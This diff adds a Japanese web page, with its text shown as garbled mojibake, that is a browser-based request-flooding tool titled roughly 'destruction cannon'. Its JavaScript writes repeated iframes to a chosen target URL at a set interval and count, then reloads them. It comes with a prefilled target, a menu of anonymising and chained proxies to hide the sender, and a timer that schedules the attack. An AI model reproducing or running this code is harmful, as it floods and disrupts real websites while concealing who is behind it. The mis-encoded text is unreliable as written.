@@ -1,0 +1,165 @@
+<HTML><TITLE>”j‰ó–CSP</TITLE>
+<BODY BGCOLOR="BLACK" TEXT="WHITE"><script type="text/javascript" charset="utf-8" src="//asumi.shinobi.jp/encount"></script><div style="text-align: center;"><div style="display: inline-block; position: relative; z-index: 9999;"><script type="text/javascript" charset="utf-8" src="//asumi.shinobi.jp/fire?f=435"></script><script type="text/javascript" charset="utf-8" src="/__sys__inactive_message.js"></script></div></div>
+<SCRIPT LANGUAGE="JavaScript">
+var MyMon0,MyDay0,MyHour0,MyMin0,MyMon1,MyDay1,MyHour1,MyMin1,MySec0,MySec1,baku,i,pp,tt,ac,timeid,add;
+add=1;
+function Watch(){
+now=new Date();
+month=now.getMonth()+1;
+day=now.getDate();
+hour=now.getHours();
+minute=now.getMinutes();
+second=now.getSeconds();
+if(hour<10){hour='0'+hour}
+if(minute<10){minute='0'+minute}
+if(second<10){second='0'+second}
+document.form.watch.value='Date:'+month+'/'+day+' - Time:'+hour+'h'+minute+'m'+second+'s';
+setTimeout("Watch()",1000);
+MyMon0=t1.value;MyMon1=t5.value;
+MyDay0=t2.value;MyDay1=t6.value;
+MyHour0=t3.value;MyHour1=t7.value;
+MyMin0=t4.value;MyMin1=t8.value;
+MySec0=0;MySec1=0;
+if(MyMon0==month && MyDay0==day && MyHour0==hour && MyMin0==minute && MySec0==second){
+set();start();pp=1;kR();}
+if(MyMon1==month && MyDay1==day && MyHour1==hour && MyMin1==minute && MySec1==second){
+pp=0;display();sta.value="|STOP|";}
+}
+function kR(){
+if(pp==1){
+timeid=setTimeout("kR()", tt);
+sta.value="UŒ‚’†‚Å‚·["+(tt/1000)+"•bŠÔŠu]|®["+(++ac)+"~"+add+"w] ="+(ac * add)+"”­‘Å‚¿‚Ü‚µ‚½";}
+win.location.reload(true);
+}
+function kS(qq){
+pp=qq;set();
+if(pp==1){start();kR();}
+else{display();sta.value="’â~‚µ‚Ü‚µ‚½";}
+}
+function start(){
+for(i=0;i<add;i++){
+		win.document.write("<iframe src='");
+		win.document.write(kushi.value);
+		win.document.write(urlEd.value);
+		win.document.write("'></iframe>");}
+}
+function set(){ac=0;tt=parseFloat(ival.value);add=parseFloat(pop.value);clearTimeout(timeid);}
+function display(){
+	sta.value="|URLƒ`ƒFƒbƒN’†|";
+	win.document.write("<iframe height=100%  width=100% src='");
+	win.document.write(kushi.value);
+	win.document.write(urlEd.value);
+	win.document.write("'></iframe>");
+	win.location.reload(true);
+}
+function proxy(){
+	sta.value="|‹øƒ`ƒFƒbƒN’†|";
+	win.document.write("<iframe height=100%  width=100% src='");
+	win.document.write(kushi.value);
+	win.document.write("http://www.cybersyndrome.net/evc.html");
+	win.document.write("'></iframe>");
+	win.location.reload(true);
+}
+function shindan(){
+	sta.value="|‹øƒ`ƒFƒbƒN’†|";
+	win.document.write("<iframe height=100%  width=100% src='");
+	win.document.write(kushi.value);
+	win.document.write("http://www.taruo.net/e/");
+	win.document.write("'></iframe>");
+	win.location.reload(true);
+}
+</SCRIPT>
+<TABLE BORDER="3" CELLSPACING="0" CELLPADDING="1">
+
+</TR>
+	<TD ALIGN="CENTER" COLSPAN="4"><FONT COLOR="#FF0000">”j‰ó–CSP</FONT></TD>
+<TR>
+<TR>
+	<TD>¡‚Ìó‘Ô</TD>
+	<TD COLSPAN="3"><input type="text" size=100% name="sta" value=" ”j‰ó–CSP€”õŠ®—¹ " READONLY></TD>
+</TR>
+<TR>
+	<TD>ƒ^[ƒQƒbƒg</TD>
+	<TD COLSPAN="3"><INPUT size=100% type="text" name="urlEd" value="http://ip.tosp.co.jp/i.asp?i=tashirohou&P=0"></TD>
+
+</TR>
+<TR>
+	<TD>‹ø</TD>
+	<TD COLSPAN="2" ><SELECT name="kushi">
+        <OPTION value="" selected>‹ø‚ğh‚³‚È‚¢</option>
+        <OPTION value="http://www.anonymization.net/">‹ø1</OPTION>
+        <OPTION value="http://anon.free.anonymizer.com/">‹ø2</OPTION>
+        <OPTION value="http://anonymouse.ws/cgi-bin/anon-www.cgi/">‹ø3</OPTION>
+
+        <OPTION value="http://www.anonsurf.de/cgi-bin/nph-asurf.cgi/000100A/">‹ø4</OPTION>
+        <OPTION value="http://www.mdsme.de/cgi-bin/nph-spinnerproxy.cgi/110110A/">‹ø5</OPTION>
+        <OPTION value="http://yamizo.org/php/tool/kusi.php?u=">PHP‹ø</OPTION>
+        <OPTION value="http://www.yorosiku.net:8080/-_-">DeleGate‹ø1</OPTION>
+        <OPTION value="http://www.yansite.net:8080/-_-">DeleGate‹ø‚Q</OPTION>
+        <OPTION value="216.31.154.76:80/-_-http://www.yansite.net:8080/-_-http://www.yorosiku.net:8080/-_-">Š®‘S‘½’i‹ø(‹øƒ`ƒFƒbƒN‚Å~‚Ü‚è‚Ü‚·j</OPTION>
+
+      </SELECT><input type="button" value="‹øƒ`ƒFƒbƒN" onClick="proxy();"><input type="button" value="ƒAƒhƒŒƒXƒ`ƒFƒbƒN" onClick="display();"><input type="button" value="‹øƒ`ƒFƒbƒN" onclick="shindan();"></TD>
+</TR>
+<TR>
+	<TD>”­ËŠÔŠu</TD>
+	<TD><input size=10 type="text" name="ival" value="1000">‡_•b(1000‡_•b=1•b)</TD>
+	<TD>–C“ª”
+	<input size=10 type="text" name="pop" value="5"></TD>
+</TR>
+<TR>
+	<TD>‘€ìƒ{ƒ^ƒ“</TD>
+
+	<TD ALIGN="CENTER"><input type="button" value="                ”­Ë                " onClick="kS(1);"></TD>
+	<TD COLSPAN="2" ALIGN="CENTER"><input type="button" value="                  ’â~                  " onClick="kS(0);"></TD>
+</TR>
+<TR>
+	<TD ROWSPAN="2">ƒ^ƒCƒ}[</TD>
+	<TD ALIGN="CENTER" ROWSPAN="2">[<INPUT size=2 type="text" name="t1" value="">/<INPUT size=2 type="text" name="t2" value="">/<INPUT size=2 type="text" name="t3" value="">/<INPUT size=2 type="text" name="t4" value="">]<BR>Œ / “ú /  / •ª</TD>
+
+	<TD ALIGN="CENTER" COLSPAN="2" ROWSPAN="2">[<INPUT size=2 type="text" name="t5" value="">/<INPUT size=2 type="text" name="t6" value="">/<INPUT size=2 type="text" name="t7" value="">/<INPUT size=2 type="text" name="t8" value="">]<BR>Œ / “ú /  / •ª</TD>
+</TR>
+<TR></TR>
+<TR><FORM NAME="form">
+</TR></FORM>
+</TR>
+	<TD COLSPAN="4"><IFRAME NAME="win" src="^—‹‘T–CSP_HELP.html" height=240 width="100%"></IFRAME>	</TD>
+
+<TR>
+</TR>
+</TABLE>
+<SCRIPT LANGUAGE="JavaScript">
+Watch();
+</SCRIPT><SCRIPT type="text/javascript">
+<!--
+function Watch() {
+var now = new Date();
+var year = now.getYear();
+var month = now.getMonth()+1;
+var date = now.getDate();
+var hour = now.getHours();
+var min = now.getMinutes();
+var sec = now.getSeconds();
+var day = now.getDay();
+
+if ( day == 0 ) { day = "“ú—j“ú" }
+if ( day == 1 ) { day = "Œ—j“ú" }
+if ( day == 2 ) { day = "‰Î—j“ú" }
+if ( day == 3 ) { day = "…—j“ú" }
+if ( day == 4 ) { day = "–Ø—j“ú" }
+if ( day == 5 ) { day = "‹à—j“ú" }
+if ( day == 6 ) { day = "“y—j“ú" }
+
+if ( month < 10 ) { month = "0" + month }
+if ( date < 10 ) { date = "0" + date }
+if ( hour < 10 ) { hour = "0" + hour }
+if ( min < 10 ) { min = "0" + min }
+if ( sec < 10 ) { sec = "0" + sec }
+
+window.status = year + "”N" + month + "Œ" + date 
++ "“ú(" + day + ")@"+ hour + "" + min + "•ª" + sec + "•b‚Å‚·‚ª‰½‚©H";
+setTimeout ("Watch()",500);
+}
+Watch()
+//-->
+</SCRIPT><div style="text-align: center;"><div style="display: inline-block; position: relative; z-index: 9999;"><script type="text/javascript" charset="utf-8" src="//asumi.shinobi.jp/fire?f=434"></script></div></div><script type="text/javascript" charset="utf-8" src="//asumi.shinobi.jp/fire?f=29"></script></BODY></HTML>
+<!-- text below generated by server. PLEASE REMOVE --></object></layer></div></span></style></noscript></table></script></applet>
